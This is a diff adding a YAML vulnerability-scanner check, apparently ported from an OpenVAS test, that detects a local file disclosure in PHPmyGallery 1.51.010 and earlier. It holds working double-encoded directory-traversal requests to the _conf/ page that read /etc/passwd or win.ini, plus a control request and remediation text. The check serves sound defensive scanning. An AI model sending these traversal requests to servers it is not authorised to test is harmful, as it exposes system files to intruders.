@@ -1,0 +1,119 @@
+# PHPmyGallery <= 1.51.010 _conf/ delsettings group file disclosure (no CVE)
+#
+# The group parameter of _conf/?action=delsettings is used as a file name without sanitising, so
+# group=..%252F..%252F...%252Fetc%252Fpasswd%2500.jpg (double-encoded traversal, NUL-terminated) makes the page
+# show the file.
+#
+# Detection (QoD 75): the traversal to /etc/passwd (or Windows win.ini) must return the file content, and the same
+# request for a file name that cannot exist must not return a marker, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_phpmygallery_58081.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control.
+uid: 2c7421b5-3b97-4252-a403-280da07cca9f
+name: "PHPmyGallery _conf delsettings local file disclosure"
+description: |
+  PHPmyGallery 1.51.010 and earlier uses the group parameter of the _conf/ page without sanitising it, which lets
+  anyone read local files through a double-encoded directory traversal.
+
+  This check requests _conf/?action=delsettings with group set to a traversal to /etc/passwd or win.ini under
+  /phpmygallery, /gallery and the web root, and reports the gallery when the reply holds the file content. The same
+  request for a file that cannot exist must not return it, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [phpmygallery, lfi, file-disclosure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/phpmygallery", "/gallery", ""]
+
+  - id: passwd
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/_conf/?action=delsettings&group=..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252Fetc%252Fpasswd%2500.jpg&picdir=Sample_Gallery&what=descriptions"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r1
+
+  - id: winini
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/_conf/?action=delsettings&group=..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252Fwindows%252Fwin.ini%2500.jpg&picdir=Sample_Gallery&what=descriptions"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r2
+
+  - id: gate
+    action: script
+    code: |
+      let a = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b = if type_of(r2.body) == "string" { r2.body } else { "" };
+      #{ ok: (r1.status == 200 && ereg("root:.*:0:0", a)) || (r2.status == 200 && ereg("\\[fonts\\]", b)) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/_conf/?action=delsettings&group=..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252Fetc%252F{{g.ctl}}%2500.jpg&picdir=Sample_Gallery&what=descriptions"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:0", b) && !ereg("\\[fonts\\]", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "PHPmyGallery _conf delsettings local file disclosure"
+        description: "The group parameter of _conf/?action=delsettings with a double-encoded traversal returned the content of a local system file, while the same request for a file that does not exist did not."
+        remediation: "Remove or restrict the _conf/ directory of PHPmyGallery to trusted networks and replace the gallery, as no vendor fix exists."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/_conf/?action=delsettings with a traversal in group returned a local system file"
+      stop: true
